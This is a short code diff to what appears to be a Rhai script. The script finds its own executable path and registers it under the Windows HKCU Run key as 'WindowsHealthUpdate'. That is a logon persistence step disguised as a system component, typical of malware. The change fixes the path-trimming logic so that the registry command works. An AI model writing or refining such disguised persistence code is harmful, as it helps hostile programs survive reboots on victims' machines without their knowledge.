@@ -11,9 +11,10 @@ let raw_path = exec_os(get_path_cmd);
 print_log("Raw Output: [" + raw_path + "]");
 
 // 2. Clean the Path
-// Rhai strings are immutable; trim() returns a new string that must be
-// assigned back, otherwise the CRLF stays embedded in the value below.
-let self_path = raw_path.trim();
+// rhai 1.24: trim() mutates the receiver in place and returns () -
+// copy first, then trim the copy as a statement.
+let self_path = raw_path;
+self_path.trim();
 
 // Additional check: If the path is empty or obviously wrong
 if self_path.len < 3 {
@@ -28,7 +29,7 @@ let reg_key = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run";
 let value_name = "WindowsHealthUpdate";
 
 // 4. Construct Reg Command
-// Note: We use 'reg add' via cmd.exe. 
+// Note: We use 'reg add' via cmd.exe.
 // We verify self_path is wrapped in quotes to handle spaces in 'Program Files'
 let cmd = "reg add \"" + reg_key + "\" /v \"" + value_name + "\" /t REG_SZ /d \"" + self_path + "\" /f";
 
